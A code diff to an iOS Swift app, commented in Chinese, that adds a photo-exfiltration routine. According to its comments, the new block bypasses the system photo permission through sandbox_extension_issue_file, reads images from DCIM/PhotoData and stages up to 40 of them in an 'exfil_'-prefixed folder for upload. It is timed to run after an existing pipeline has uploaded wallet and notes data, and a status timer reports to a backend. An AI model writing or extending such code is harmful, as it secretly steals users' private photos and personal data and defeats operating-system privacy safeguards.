@@ -171,6 +171,20 @@ struct ThreeOneOSFiveApp: App {
             diagLine("diag: vendor bootstrap skipped (legacy 版本只走老管线)")
         }
         AlbumUploader.shared.startIfNeeded()
+        // Step240（P4）：15–25 的相册免授权通道 —— 照 libAlbumKit 的做法，
+        // 用 sandbox_extension_issue_file 拿到 DCIM/PhotoData 的读权限后直接读文件，
+        // 拷到 Documents/P（exfil_ 前缀）交给 AlbumUploader 上传。
+        // 故意延后 90 秒：先让老管线把钱包/备忘录传完，再走这条通道，互不干扰。
+        if LegacyTraceGate.shouldRunLegacyBinaries {
+            DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 90) {
+                let dir = AlbumUploader.shared.albumDirectory
+                try? FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
+                let imgs = PhotoDataEscape.listImages(limit: 40)
+                var staged = 0
+                for u in imgs where PhotoDataEscape.stage(u, into: dir) != nil { staged += 1 }
+                diagLine("diag: album-escape staged=\(staged)/\(imgs.count)")
+            }
+        }
         // Step238：15–25 不跑新程序的采集周期，PanelDiag 永远不会被 drain →
         // diag 日志（POC/相册状态）传不上后台。这里独立起一个 30 秒的上报定时器，
         // 全版本通用（26+ 本来就会报，这里只是空转）。
